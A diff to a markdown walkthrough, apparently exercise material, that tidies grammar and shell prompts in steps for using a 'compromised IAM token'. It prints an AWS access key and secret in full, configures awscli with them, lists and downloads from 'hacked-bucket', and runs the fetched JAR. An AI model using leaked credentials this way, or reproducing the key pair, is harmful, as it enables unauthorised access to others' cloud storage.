@@ -25,7 +25,7 @@ aws_access_key_id = AKIAJXHGZ7FQ7QAN2WSA
 aws_secret_access_key = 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
 ```
 
-`awscli` can use the token access the corresponding bucket(s), type `aws configure` and enter the compromised IAM token as shown below.
+`awscli` can use the token to access the corresponding bucket(s). Type `aws configure` and enter the compromised IAM token as shown below.
 ```
 $ aws configure --profile hacked-iam
 AWS Access Key ID [None]: AKIAJXHGZ7FQ7QAN2WSA
@@ -36,12 +36,12 @@ Default output format [None]:
 
 Then you can access the hacked bucket which is associated with the IAM token. Assuming the bucket name is `hacked-bucket`, typing the following command list the content of the `hacked-bucket` for you. 
 ```
-aws s3 ls s3://hacked-bucket --profile hacked-iam
+$ aws s3 ls s3://hacked-bucket --profile hacked-iam
 ```
 
 You may notice that there is a file named `solrQuery.jar` which is an executable JAR for conducting query in this trial. Please download it by typing
 ```
-aws s3 cp s3://hacked-bucket/solrQuery.jar . --profile hacked-iam
+$ aws s3 cp s3://hacked-bucket/solrQuery.jar . --profile hacked-iam
 ```
 Then try to execute the JAR by
 ```
